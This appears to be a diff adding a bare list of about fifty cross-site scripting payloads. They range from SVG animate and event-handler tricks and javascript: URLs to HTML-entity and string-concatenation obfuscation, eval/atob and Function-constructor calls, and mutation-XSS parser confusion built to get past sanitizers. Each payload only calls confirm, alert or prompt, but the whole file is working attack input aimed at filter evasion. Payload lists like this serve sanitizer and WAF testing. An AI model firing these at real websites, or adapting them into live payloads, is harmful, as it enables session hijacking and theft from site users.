@@ -1,0 +1,54 @@
+<svg>x<set attributeName=onload to=confirm(1)>
+<svg><set attributeName=onload to=confirm(1)>
+<svg x><set attributeName=onload to=confirm(1)></svg>
+<svg><animate attributeName=href values=javascript:confirm(1) />
+<svg><a><animate attributeName=href values=javascript:confirm(1) /></a></svg>
+<svg><set attributeName=href to=javascript:confirm(1)></set>
+<details open ontoggle=confirm(1)>
+<input autofocus onfocus=confirm(1)>
+<select autofocus onfocus=confirm(1)>
+<textarea autofocus onfocus=confirm(1)>
+<keygen autofocus onfocus=confirm(1)>
+<video><source onerror=confirm(1)>
+<audio src=x onerror=confirm(1)>
+<form><button formaction=javascript:confirm(1)>x
+<input type=submit formaction=javascript:confirm(1)>
+<object data=javascript:confirm(1)>
+<embed src=javascript:confirm(1)>
+<iframe srcdoc="<img src=x onerror=confirm(1)>">
+<iframe srcdoc="&lt;script&gt;confirm(1)&lt;/script&gt;">
+<meta http-equiv=refresh content="0;url=javascript:confirm(1)">
+<meta http-equiv=refresh content="0;url=data:text/html,<script>confirm(1)</script>">
+<svg onload=confirm&lpar;1&rpar;>
+<svg onload=confirm&#40;1&#41;>
+<svg onload=&#99;onfirm(1)>
+<svg onload=&#x63;onfirm(1)>
+<svg onload=&#99&#111&#110&#102&#105&#114&#109(1)>
+<svg onload=confirm&#40;1>
+<svg onload=\u0063onfirm(1)>
+<svg onload=top['con'+'firm'](1)>
+<svg onload=globalThis['co'+'nfirm'](1)>
+<svg onload=window['ale'%2B'rt'](1)>
+<svg onload=eval(atob('Y29uZmlybSgxKQ=='))>
+<svg onload=eval(String.fromCharCode(99,111,110,102,105,114,109,40,49,41))>
+<svg onload=setTimeout('confirm(1)')>
+<svg onload=setTimeout(confirm,0,1)>
+<svg onload=setInterval(confirm,0,1)>
+<svg onload=Function('confirm(1)')()>
+<svg onload=constructor.constructor('confirm(1)')()>
+<svg onload=[confirm].map(confirm=>confirm(1))>
+<svg onload=with(document)confirm(1)>
+<svg onload=alert`1`>
+<svg onload=confirm`1`>
+<svg onload=prompt`1`>
+<script>onerror=confirm;throw 1</script>
+<script>onerror=alert;throw'xss'</script>
+<script>Promise.resolve().then(confirm.bind(null,1))</script>
+<script>[]["flat"]["constructor"]("confirm(1)")()</script>
+<script>throw(new Error(confirm(1)))</script>
+<noscript><p title="</noscript><img src=x onerror=confirm(1)>">
+<style>a[href="</style><img src=x onerror=confirm(1)>"]{}</style>
+<xmp><p title="</xmp><img src=x onerror=confirm(1)>">
+<math><mtext><table><mglyph><style><img src=x onerror=confirm(1)>
+<form><math><mtext></form><form><mglyph><svg><mtext><style><img src=. onerror=confirm(1)>
+<!--><img src=x onerror=confirm(1)>
